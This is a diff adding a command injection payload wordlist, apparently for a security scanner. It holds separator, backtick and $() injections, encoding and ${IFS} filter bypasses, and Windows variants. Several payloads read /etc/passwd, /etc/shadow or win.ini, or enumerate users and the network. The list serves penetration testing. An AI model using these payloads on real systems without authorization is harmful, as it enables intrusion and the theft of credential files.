@@ -1,0 +1,125 @@
+# Command Injection Test Payloads
+# Covers: pipe, semicolon, backtick, $(), &&, ||, newline, encoding bypass
+; id
+; whoami
+; uname -a
+; cat /etc/passwd
+| id
+| whoami
+| cat /etc/passwd
+| uname -a
+|| id
+|| whoami
+&& id
+&& whoami
+`id`
+`whoami`
+$(id)
+$(whoami)
+$(cat /etc/passwd)
+;id
+;whoami
+;uname -a
+|id
+|whoami
+||id
+&&id
+; ls -la
+| ls -la
+; pwd
+| pwd
+; env
+| env
+; echo vulnerable
+| echo vulnerable
+`echo vulnerable`
+$(echo vulnerable)
+; cat /etc/shadow
+| cat /etc/shadow
+; cat /etc/hosts
+| cat /etc/hosts
+; ifconfig
+| ifconfig
+; ip addr
+| ip addr
+; netstat -an
+| netstat -an
+; ps aux
+| ps aux
+; df -h
+| df -h
+;ls
+|ls
+& id
+& whoami
+& ls
+%0aid
+%0awhoami
+%0als
+%0a id
+%0a whoami
+%0d%0aid
+%0d%0awhoami
+\nid
+\nwhoami
+;echo${IFS}vulnerable
+|echo${IFS}vulnerable
+;cat${IFS}/etc/passwd
+|cat${IFS}/etc/passwd
+;{id}
+|{id}
+$(sleep 5)
+; sleep 5
+| sleep 5
+`sleep 5`
+; ping -c 3 127.0.0.1
+| ping -c 3 127.0.0.1
+; curl http://127.0.0.1
+| curl http://127.0.0.1
+; wget http://127.0.0.1
+| wget http://127.0.0.1
+;echo "vulnerable" > /tmp/pry_test
+|echo "vulnerable" > /tmp/pry_test
+a]]; id
+a## id
+a" || id
+a' || id
+a; id #
+a| id #
+a`id`#
+a$(id)#
+%26 id
+%26%26 id
+%7C id
+%3B id
+%60id%60
+%24(id)
+\x0aid
+\x0awhoami
+$IFS
+;$IFS'id'
+{cat,/etc/passwd}
+cat$IFS/etc/passwd
+cat${IFS}/etc/passwd
+X=$'cat\x20/etc/passwd'&&$X
+/bin/cat /etc/passwd
+/bin/sh -c id
+/bin/bash -c whoami
+dir
+dir C:\
+type C:\windows\win.ini
+& type C:\windows\win.ini
+| type C:\windows\win.ini
+; type C:\windows\win.ini
+& dir C:\
+| dir C:\
+& ipconfig
+| ipconfig
+& net user
+| net user
+& systeminfo
+| systeminfo
+& tasklist
+| tasklist
+& whoami /all
+| whoami /all
